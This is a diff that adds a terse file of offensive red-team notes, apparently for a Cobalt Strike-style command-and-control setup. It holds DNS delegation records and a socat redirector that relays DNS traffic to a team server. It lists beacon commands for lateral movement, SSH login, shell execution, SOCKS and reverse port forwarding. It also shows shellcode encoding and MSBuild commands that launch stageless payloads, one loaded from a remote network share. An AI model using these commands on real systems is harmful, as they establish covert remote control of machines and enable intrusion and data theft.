@@ -1,0 +1,29 @@
+NS  example.com                     directs to 10.10.10.10.            86400
+NS  polling.campaigns.example.com   directs to campaigns.example.com. 3600
+A campaigns.example.com           directs to 10.10.10.10             3600
+systemctl disable systemd-resolved
+systemctl stop systemd-resolved
+rm /etc/resolv.conf
+echo "nameserver 8.8.8.8" >  /etc/resolv.conf
+echo "nameserver 8.8.4.4" >>  /etc/resolv.conf
+socat -T 1 udp4-listen:53,fork udp4:teamserver.example.net:53
+link [host] [pipename]
+connect [host] [port]
+unlink [host] [PID]
+jump [exec] [host] [pipe]
+beacon> help ssh
+Use: ssh [target:port] [user] [pass]
+Spawn an SSH client and attempt to login to the specified target
+beacon> help ssh-key
+Use: ssh [target:port] [user] [/path/to/key.pem]
+upload                    Upload a file
+download                  Download a file
+socks                     Start SOCKS4a server to relay traffic
+sudo                      Run a command via sudo
+rportfwd                  Setup a reverse port forward
+shell                     Execute a command via the shell
+* Attacks > Packages > Payload Generator
+* Attacks > Packages > Scripted Web Delivery (S)
+$ python2 ./shellcode_encoder.py -cpp -cs -py payload.bin MySecretPassword xor
+$ C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe C:\Windows\Temp\dns_raw_stageless_x64.xml
+$ %windir%\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe \\10.10.10.10\Shared\dns_raw_stageless_x86.xml
